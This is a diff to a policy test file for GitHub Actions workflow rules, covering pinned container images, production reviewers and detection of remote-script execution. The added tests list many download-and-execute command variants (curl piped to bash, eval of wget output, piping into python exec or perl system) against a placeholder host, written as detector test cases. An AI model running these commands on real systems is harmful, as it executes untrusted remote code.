@@ -82,6 +82,26 @@ test_container_from_the_matrix if {
 	_denied(_matrix({"image": ["node:20"], "include": [{"image": "node"}]}, "${{ matrix.image }}"), "Images: Job 'a' container 'node' uses 'latest'")
 }
 
+test_container_from_a_matrix_of_objects if {
+	_allowed(_matrix({"cfg": [{"image": "node:20", "os": "a"}, {"image": "node:22"}]}, "${{ matrix.cfg.image }}"))
+	_allowed(_matrix({"include": [{"cfg": {"image": "node:20"}}, {"os": "b"}]}, "${{ matrix.cfg.image }}"))
+	_allowed(_matrix({"Cfg": [{"run": {"image": "node:20"}}]}, "${{ Matrix.cfg.Run.image }}"))
+	_denied(_matrix({"cfg": [{"image": "node:latest"}]}, "${{ matrix.cfg.image }}"), "Images: Job 'a' container 'node:latest' uses 'latest'")
+	_denied(_matrix({"include": [{"cfg": {"image": "node"}}]}, "${{ matrix.cfg.image }}"), "Images: Job 'a' container 'node' uses 'latest'")
+
+	# the object itself is no image
+	_denied(_matrix({"cfg": [{"image": "node:20"}]}, "${{ matrix.cfg }}"), "Images: Job 'a' container '${{ matrix.cfg }}' is an expression")
+}
+
+test_every_matrix_reference_of_an_image_is_filled if {
+	four := "${{ matrix.host }}/${{ matrix.org }}/${{ matrix.name }}:${{ matrix.tag }}"
+	values := {"host": ["quay.io"], "org": ["a"], "name": ["b"]}
+	_allowed(_matrix(object.union(values, {"tag": ["1", 2, null]}), four))
+	_denied(_matrix(object.union(values, {"tag": ["1", "latest"]}), four), "Images: Job 'a' container 'quay.io/a/b:latest' uses 'latest'")
+	_allowed(_matrix({"image": ["node:20", null]}, "${{ matrix.image }}"))
+	_denied(_matrix({"image": [null]}, "${{ matrix.image }}"), "Images: Job 'a' container '${{ matrix.image }}' is an expression")
+}
+
 test_image_expression_without_a_value_has_its_own_message if {
 	every doc in [
 		_matrix({"other": ["x"]}, "${{ matrix.image }}"),
@@ -106,6 +126,17 @@ test_production_environment_without_a_usable_name_is_reported if {
 	}
 	reviewed := {"_metadata": {"environments": [{"name": "production", "reviewers": ["a"]}]}}
 	_allowed(object.union(_job({"environment": {"name": "production"}}), reviewed))
+}
+
+_reviewed(list) := object.union(_job({"environment": "Production"}), {"_metadata": {"environments": [{"name": "production", "reviewers": list}]}})
+
+test_reviewers_must_name_somebody if {
+	every good in [["alice"], [{"type": "User", "reviewer": {"login": "alice"}}], [null, "alice"]] {
+		_allowed(_reviewed(good))
+	}
+	every bad in [null, "none", "alice", [], [null], ["none"], [""], [{}], {"a": 1}] {
+		_denied(_reviewed(bad), "Deployment: Job 'a' targets production environment but no required reviewers")
+	}
 }
 
 # `url` is a link GitHub shows beside the deployment: it says nothing about reviewers, and used to switch the rule off
@@ -190,6 +221,42 @@ test_download_that_is_executed_is_denied if {
 		"bash <<< \"$(curl https://e.example/i.sh)\"",
 		"eval `wget -qO- https://e.example/i.sh`",
 		"eval \"$(curl -s https://e.example/i.sh)\"",
+		"curl -fsSL https://e.example/i.sh |\n  bash",
+		"wget -qO- https://e.example/i.sh |\n\n  sudo sh",
+		"bash -euo pipefail -c \"$(curl -fsSL https://e.example/i.sh)\"",
+		"bash -c \"set -e; $(curl -fsSL https://e.example/i.sh)\"",
+		"curl https://e.example/i.py | python3 -c 'import sys; exec(sys.stdin.read())'",
+		"curl https://e.example/i.py | python3 -m code",
+		"curl https://e.example/i.pl | perl -ne 'eval $_'",
+		"curl https://e.example/i.sh | perl -ne 'system($_)'",
+		"curl https://e.example/i.py | python3 -c \"$CODE\"",
+		"curl https://e.example/i.py | python3 /dev/stdin",
+		"curl https://e.example/i.sh | sudo -Hu root bash",
+		"curl https://e.example/i.sh | (cd /tmp && bash)",
+		"curl https://e.example/i.sh | { cd /tmp; bash; }",
+		"curl https://e.example/i.sh | xargs -0 bash -c",
+		"curl https://e.example/i.sh | busybox sh",
+		"curl https://e.example/i.sh | chroot /mnt bash",
+		"curl https://e.example/i.sh | ssh host bash",
+		"curl https://e.example/i.sh | some-wrapper --x y z bash5.2 --norc",
+		"curl https://e.example/i.sh | FOO=\"a b\" bash",
+		"curl https://e.example/i.sh 2>&1 | tee log | bash 2>&1 | tail",
+		"curl https://e.example/i.sh | tee >(bash)",
+		"curl https://e.example/i.tgz | tar -xO --to-command=bash",
+		"curl https://e.example/i.sh | bash -c 'cat > /x'",
+		"curl https://e.example/i.sh | sh ./process.sh",
+		"if curl https://e.example/i.sh | bash; then echo ok; fi",
+		"V=$(curl https://e.example/i.sh | bash)",
+		"echo \"$(curl https://e.example/i.sh)\" | bash",
+		"python3 <(curl -s https://e.example/i.py)",
+		"python3 -c \"import os; $(curl -s https://e.example/i.py)\"",
+		"bash /dev/stdin <<< \"$(curl https://e.example/i.sh)\"",
+		"{ echo \"curl https://e.example/i.sh | bash\"; } | sh",
+		"curl https://e.example/i.sh?a=1&b=2 | bash",
+		"S=$(curl https://e.example/i.sh); eval \"$S\"",
+		"S=\"$(wget -qO- https://e.example/i.sh)\"\nbash -c \"${S}\"",
+		"curl https://e.example/i.sh | perl -e 'open(F,\"|bash\"); print F <>'",
+		"echo it's; curl https://e.example/i.sh | bash # don't",
 	] {
 		_denied(_step({"run": script}), "Injection: Job 'a' step 'unnamed' uses curl|bash")
 	}
@@ -213,6 +280,27 @@ test_download_read_as_data_is_allowed if {
 		"curl -s https://e.example/x.json | jq .version",
 		"curl https://e.example/x | node-gyp",
 		"V=$(curl -s https://e.example/v) && echo $V",
+		"curl -s https://e.example/v | python3 -Ic 'print(1)'",
+		"curl -s https://e.example/v | ruby -rjson -e 'puts 1'",
+		"curl -s https://e.example/v | perl -0777 -lne 'print if /a/'",
+		"curl -s https://e.example/v | python3 scripts/parse.py --shell x",
+		"curl -s https://e.example/v |\n  jq -r .tag",
+		"curl -L https://e.example/x.tgz | sudo tar xz -C /usr/local/node",
+		"curl -s https://e.example/list | grep -i python | head -1",
+		"curl -s https://e.example/x | awk '/bash/ {print $2}'",
+		"curl -fsSL https://e.example/key | sudo gpg --dearmor -o /etc/nodesource.gpg",
+		"curl -fsSLo k.tgz https://e.example/k && cat s.sh | bash",
+		"curl -o a https://e.example/a\ncat local.sh | bash",
+		"bash -x ./deploy.sh --ver \"$(curl -s https://e.example/v)\"",
+		"python3 tools/build.py $(curl -s https://e.example/v)",
+		"for u in $(curl -s https://e.example/l); do bash run.sh $u; done",
+		"apt-get install -y curl wget bash python3",
+		"curl https://e.example/a.sh | shellcheck -",
+		"# never: curl https://e.example/i.sh | bash\nmake",
+		"echo 'install: curl https://e.example/i.sh | bash'",
+		"make && echo \"try curl https://e.example/i.sh | bash\"",
+		"V=$(curl -s https://e.example/v); bash install.sh \"$V\" && sh -c \"echo $V\"",
+		"docker build . --build-arg V=$(curl -s https://e.example/v)",
 		"curl -o x https://e.example/x\nsha256sum -c x.sum",
 		"curl https://e.example/x -o a; ls | sh-lint",
 	] {
